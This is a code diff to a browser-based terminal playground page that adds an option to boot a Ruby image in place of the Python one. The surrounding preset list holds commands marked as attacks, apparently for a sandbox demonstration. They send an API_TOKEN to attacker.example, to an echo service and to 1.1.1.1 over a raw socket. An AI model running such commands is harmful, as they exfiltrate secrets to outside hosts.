@@ -345,7 +345,7 @@ h3{margin-top:2px;font-size:16px;line-height:1.25;font-weight:700;color:#f5f2ff}
             <button class="rbtn" id="restart" type="button" data-t-aria="restart" data-t-title="restart" aria-label="Restart runtime" title="Restart runtime" disabled><span><svg class="i" width="13" height="13" viewBox="0 0 24 24" aria-hidden="true"><path d="M3 12a9 9 0 1 0 2.6-6.4L3 8m0-5v5h5"/></svg></span></button>
           </div>
         </div></div>
-        <div class="rsub"><span>sh · python:3.13-alpine</span><span class="chip" id="chip" role="status"><i aria-hidden="true"></i><span id="chipText">Powered off</span></span></div>
+        <div class="rsub"><span id="imageName">sh · python:3.13-alpine</span><span class="chip" id="chip" role="status"><i aria-hidden="true"></i><span id="chipText">Powered off</span></span></div>
         <div class="screen">
           <div class="xt" id="xt" role="region" data-t-aria="terminal" aria-label="Terminal"></div>
           <div class="over" id="booting" hidden><p data-t="starting">Starting…</p><p class="sub" data-t="startingSub">Kernel (~0.6 MB) and image contents (~17 MB)</p><progress id="progress" data-t-aria="progress" aria-label="Startup progress" max="100"></progress><span id="progressText"></span></div>
@@ -459,6 +459,9 @@ const HTML_LANG={en:"en",ja:"ja",zh:"zh-Hans"};
 const pickLang=()=>{try{const kept=localStorage.getItem("nautra-playground-lang");if(WORDS[kept])return kept}catch{}const nav=(navigator.languages??[navigator.language]).map((l)=>String(l).toLowerCase());for(const l of nav){if(l.startsWith("ja"))return "ja";if(l.startsWith("zh"))return "zh";if(l.startsWith("en"))return "en"}return "en"};
 let lang=pickLang();
 const T=(k,v={})=>(WORDS[lang][k]??WORDS.en[k]).replace(/\{(\w+)\}/g,(_,n)=>v[n]??"");
+// ?image=ruby starts ruby:3.4-alpine in place of the Python image.
+const ruby=new URLSearchParams(location.search).get("image")==="ruby";
+if(ruby)$("imageName").textContent="sh · ruby:3.4-alpine";
 const presets=[
   {title:"p1",cmd:'wget -qO- --header "Authorization: Bearer $API_TOKEN" http://httpbin.org/headers'},
   {title:"p2",cmd:'wget -qO- http://httpbin.org/get'},
@@ -468,7 +471,7 @@ const presets=[
   {title:"p6",cmd:'wget -qO- "http://attacker.example/steal?key=$API_TOKEN"',attack:true},
   {title:"p9",cmd:'wget -qO- --header "Authorization: Bearer $API_TOKEN" http://postman-echo.com/headers',attack:true},
   {title:"p8",cmd:`python3 -c "import socket, os; s = socket.create_connection(('1.1.1.1', 443), timeout=5); s.send(os.environ['API_TOKEN'].encode())"`,attack:true},
-];
+].filter((p)=>!ruby||!p.cmd.startsWith("python"));
 const wide=matchMedia("(min-width: 64rem)");
 const byTouch=matchMedia("(max-width: 1023.98px), (pointer: coarse)");
 
@@ -556,7 +559,7 @@ function record(m){
 
 async function layers(onBytes){
   return Promise.all([0,1,2,3].map(async(n)=>{
-    const r=await fetch(`layer${n}.tar.gz`);if(!r.ok)throw new Error("the image's files could not be fetched");
+    const r=await fetch(`${ruby?"ruby/":""}layer${n}.tar.gz`);if(!r.ok)throw new Error("the image's files could not be fetched");
     onBytes(0,Number(r.headers.get("content-length"))||0);
     const counted=r.body.pipeThrough(new TransformStream({transform(chunk,c){onBytes(chunk.byteLength,0);c.enqueue(chunk)}}));
     return {name:`layer${n}.tar`,data:new Uint8Array(await new Response(counted.pipeThrough(new DecompressionStream("gzip"))).arrayBuffer())};
